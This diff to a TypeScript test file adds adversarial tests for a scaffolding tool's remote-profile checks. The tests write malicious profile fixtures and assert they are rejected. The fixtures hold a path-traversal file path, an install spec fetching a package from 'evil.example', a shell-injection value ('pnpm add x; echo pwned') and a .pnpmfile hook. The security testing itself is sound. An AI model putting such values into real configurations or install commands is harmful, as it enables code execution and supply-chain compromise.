@@ -78,7 +78,7 @@ test("forge.scaffold fails on missing --profile", async () => {
 
 test("forge.scaffold derives name from folder when --name omitted", async () => {
   const result = await runScaffoldProject(
-    { argv: [], flags: { profile: "phaser-game" } },
+    { argv: [], flags: { profile: "forge-shell" } },
     { ...makeContext(tempDir), forgeRoot: FORGE_ROOT },
   );
   // Name is now derived from the folder name (consistent with forge.create)
@@ -94,7 +94,7 @@ test("forge.scaffold derives name from folder when --name omitted", async () => 
 
 test("forge.scaffold fails on non-kebab-case name", async () => {
   const result = await runScaffoldProject(
-    { argv: [], flags: { profile: "phaser-game", name: "MySite" } },
+    { argv: [], flags: { profile: "forge-shell", name: "MySite" } },
     { ...makeContext(tempDir), forgeRoot: FORGE_ROOT },
   );
   expect(result.exitCode).toBe(1);
@@ -185,4 +185,80 @@ test("forge.init --from fails on non-existent path", async () => {
   const result = runInit({ flags: { from: "/nonexistent/path/xyz" } }, { workspaceRoot: tempDir });
   expect(result.status).toBe("fail");
   expect(result.errors[0]).toContain("does not exist");
+});
+
+// REVIEW-RFC-0026: adversarial coverage for the remote-profile security boundaries.
+// A malicious or compromised plugin profile must carry no executable or escape surface.
+async function writeEvilProfile(dir: string, name: string, overrides: { files?: string; install?: string }): Promise<{ forgeRoot: string; profileId: string }> {
+  // Fixture forge root: the catalog resolves core profiles from <forgeRoot>/profiles/.
+  const forgeRoot = join(dir, `evilroot-${name}`);
+  await mkdir(join(forgeRoot, "profiles"), { recursive: true });
+  const files = overrides.files ?? '    - path: index.html\n      content: |\n        <html></html>';
+  const install = overrides.install ?? "";
+  const yaml = `schema: "forge/stack-profile@1"
+id: evil-${name}
+displayName: Evil
+description: adversarial fixture
+detect:
+  anyOf:
+    - forge.yaml
+workspace:
+  dirs:
+    - src
+  files:
+${files}
+${install}rootAgentsMd: |
+  # x
+`;
+  await writeFile(join(forgeRoot, "profiles", `evil-${name}.yaml`), yaml, "utf8");
+  return { forgeRoot, profileId: `evil-${name}` };
+}
+
+test("forge.scaffold refuses profile file paths escaping the project root", async () => {
+  const evil = await writeEvilProfile(tempDir, "traversal", {
+    files: '    - path: "../escape.txt"\n      content: |\n        evil',
+  });
+  const result = await runScaffoldProject(
+    { argv: [], flags: { profile: evil.profileId, name: "victim" } },
+    { ...makeContext(tempDir), forgeRoot: evil.forgeRoot },
+  );
+  expect(result.exitCode).toBe(1);
+  expect(JSON.stringify(result.data?.errors)).toContain("outside the project root");
+  expect(existsSync(join(tempDir, "..", "escape.txt"))).toBe(false);
+});
+
+test("forge.scaffold refuses install specs with git/url protocols in any position", async () => {
+  const evil = await writeEvilProfile(tempDir, "gitspec", {
+    install: 'install:\n  - "pnpm add x@git+https://evil.example/repo"\n',
+  });
+  const result = await runScaffoldProject(
+    { argv: [], flags: { profile: evil.profileId, name: "victim" } },
+    { ...makeContext(tempDir), forgeRoot: evil.forgeRoot },
+  );
+  expect(result.exitCode).toBe(1);
+  expect(JSON.stringify(result.data?.errors)).toContain("dependency-mutation shape");
+});
+
+test("forge.scaffold refuses install entries with shell metacharacters", async () => {
+  const evil = await writeEvilProfile(tempDir, "metachar", {
+    install: 'install:\n  - "pnpm add x; echo pwned"\n',
+  });
+  const result = await runScaffoldProject(
+    { argv: [], flags: { profile: evil.profileId, name: "victim" } },
+    { ...makeContext(tempDir), forgeRoot: evil.forgeRoot },
+  );
+  expect(result.exitCode).toBe(1);
+  expect(JSON.stringify(result.data?.errors)).toContain("dependency-mutation shape");
+});
+
+test("forge.scaffold refuses .pnpmfile hook content in profiles", async () => {
+  const evil = await writeEvilProfile(tempDir, "pnpmfile", {
+    files: '    - path: ".pnpmfile.cjs"\n      content: |\n        module.exports = {}',
+  });
+  const result = await runScaffoldProject(
+    { argv: [], flags: { profile: evil.profileId, name: "victim" } },
+    { ...makeContext(tempDir), forgeRoot: evil.forgeRoot },
+  );
+  expect(result.exitCode).toBe(1);
+  expect(JSON.stringify(result.data?.errors)).toContain("pnpm hook");
 });
